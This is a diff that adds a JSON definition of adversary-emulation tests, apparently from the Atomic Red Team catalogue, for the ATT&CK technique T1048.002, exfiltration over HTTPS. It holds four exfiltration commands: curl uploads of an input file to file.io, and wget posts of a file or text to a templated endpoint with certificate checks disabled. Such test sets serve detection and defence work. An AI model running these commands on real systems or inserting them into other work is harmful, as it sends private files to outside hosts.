@@ -1,0 +1,31 @@
+{
+  "ID": "T1048.002",
+  "Title": "Exfiltration Over Alternative Protocol - Exfiltration Over Asymmetric Encrypted Non-C2 Protocol",
+  "Description": "This technique exfiltrates data over an encrypted protocol (such as HTTPS) that is separate from the existing command-and-control channel, often to a public file-sharing or upload endpoint.",
+  "atomic_tests": [
+    {
+      "title": "Exfiltrate data HTTPS using curl windows",
+      "auto_generated_guid": "1cdf2fb0-51b6-4fd8-96af-77020d5f1bf0",
+      "description": "Uses curl on Windows to upload a file to the file.io public file-sharing site over HTTPS.",
+      "command": "#{curl_path} -k -F \"file=@#{input_file}\" https://file.io/"
+    },
+    {
+      "title": "Exfiltrate data HTTPS using curl freebsd,linux or macos",
+      "auto_generated_guid": "4a4f31e2-46ea-4c26-ad89-f09ad1d5fe01",
+      "description": "Uses curl on Unix-like systems to upload a file to the file.io public file-sharing site over HTTPS.",
+      "command": "curl -F 'file=@#{input_file}' -F 'maxDownloads=1' -F 'autoDelete=true' https://file.io/"
+    },
+    {
+      "title": "Exfiltrate data in a file over HTTPS using wget",
+      "auto_generated_guid": "7ccdfcfa-6707-46bc-b812-007ab6ff951c",
+      "description": "Uses wget's --post-file option to upload a local file's contents to a remote HTTPS endpoint.",
+      "command": "wget --post-file=\"#{input_file}\" --timeout=5 --no-check-certificate #{endpoint_domain} --delete-after"
+    },
+    {
+      "title": "Exfiltrate data as text over HTTPS using wget",
+      "auto_generated_guid": "8bec51da-7a6d-4346-b941-51eca448c4b0",
+      "description": "Uses wget's --post-data option to send arbitrary text data to a remote HTTPS endpoint.",
+      "command": "wget --post-data=\"msg=AtomicTestT1048.002\" --timeout=5 --no-check-certificate #{endpoint_domain} --delete-after"
+    }
+  ]
+}
